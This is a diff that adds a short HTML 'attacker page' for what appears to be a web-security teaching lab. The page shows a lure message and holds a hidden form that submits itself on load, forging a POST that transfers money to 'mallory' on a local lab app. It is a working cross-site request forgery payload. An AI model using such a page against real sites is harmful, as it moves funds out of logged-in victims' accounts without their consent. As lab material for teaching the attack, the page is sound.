@@ -1,0 +1,9 @@
+<!doctype html>
+<!-- Lab 2.5 "attacker page". Serve it on a DIFFERENT port: python3 -m http.server 8000
+     then open http://localhost:8000/evil.html while logged in to the lab on 127.0.0.1:5000. -->
+<h1>You won a free sticker!</h1>
+<form id="f" action="http://127.0.0.1:5000/transfer" method="post">
+  <input type="hidden" name="to" value="mallory">
+  <input type="hidden" name="amount" value="100">
+</form>
+<script>document.getElementById('f').submit()</script>
